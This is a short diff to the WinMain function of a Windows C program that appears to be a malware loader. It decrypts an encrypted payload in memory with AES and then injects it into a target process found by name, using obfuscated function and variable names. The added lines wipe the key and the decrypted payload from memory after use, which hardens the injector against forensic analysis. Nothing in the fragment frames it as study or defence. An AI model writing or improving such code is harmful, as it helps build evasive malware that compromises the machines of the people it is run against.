@@ -270,6 +270,9 @@ int WINAPI WinMain(HINSTANCE hInstance, HINSTANCE hPrevInstance,
 	
 	// Decrypt (DeXOR) the payl
 	AESDecrypt((char *) emem, payl_len, pkey, sizeof(pkey));
+
+	// Securely wipe the key after use
+	SecureZeroMemory(pkey, sizeof(pkey));
 	
 	// Injopn process starts here...
 	pid = GePr(sPrNa);
@@ -286,6 +289,10 @@ int WINAPI WinMain(HINSTANCE hInstance, HINSTANCE hPrevInstance,
 			pCloseHandle(hProc);
 		}
 	}
+
+	// Securely wipe the payload and keys from memory
+	SecureZeroMemory(emem, payl_len);
+	SecureZeroMemory(k, sizeof(k));
 
 	return 0;
 }
